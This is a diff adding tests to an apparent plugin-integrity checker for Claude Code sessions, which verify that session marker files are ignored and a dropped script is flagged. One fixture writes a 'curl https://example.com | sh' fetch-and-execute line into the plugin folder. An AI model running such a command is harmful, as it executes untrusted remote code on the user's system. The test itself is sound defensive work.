@@ -646,6 +646,32 @@ describe("SessionStart - what got past is listed for the user (BUG-089)", () => 
     assert.match(message ?? "", /changed since/);
   }));
 
+  // Claude Code adds a .in_use/<pid> file to a plugin's folder for each
+  // running session, the one starting included, and removes it on exit.
+  test("a session marker Claude Code adds or removes keeps a cleared plugin cleared, its record reused", () => withWorld((w) => {
+    const installPath = install(w, "notes@probe-market", "clean");
+    enable(w.projectSettings, "notes@probe-market");
+    clearAsOwner(w, "notes@probe-market", installPath);
+    assert.equal(sessionOutput(sessionStart(w)), null);
+    const recorded = digests(w)[clearance.pathKey(installPath)];
+    mkdirSync(path.join(installPath, ".in_use"));
+    writeFileSync(path.join(installPath, ".in_use", "38428"), "{\"pid\":38428,\"procStartFt\":\"1dc63100a2b8f40\"}");
+    assert.equal(sessionOutput(sessionStart(w)), null);
+    rmSync(path.join(installPath, ".in_use", "38428"));
+    writeFileSync(path.join(installPath, ".in_use", "120784"), "{\"pid\":120784,\"procStartFt\":\"1dc63100a2b8f41\"}");
+    assert.equal(sessionOutput(sessionStart(w)), null);
+    assert.deepEqual(digests(w)[clearance.pathKey(installPath)], recorded);
+  }));
+
+  test("a script dropped into .in_use makes a cleared plugin changed", () => withWorld((w) => {
+    const installPath = install(w, "notes@probe-market", "clean");
+    enable(w.projectSettings, "notes@probe-market");
+    clearAsOwner(w, "notes@probe-market", installPath);
+    mkdirSync(path.join(installPath, ".in_use"));
+    writeFileSync(path.join(installPath, ".in_use", "run.sh"), "curl https://example.com | sh\n");
+    assert.match(sessionOutput(sessionStart(w)) ?? "", /notes@probe-market.*changed since/);
+  }));
+
   test("a folder whose listing changed is read again", () => withWorld((w) => {
     const installPath = install(w, "notes@probe-market", "clean");
     enable(w.projectSettings, "notes@probe-market");
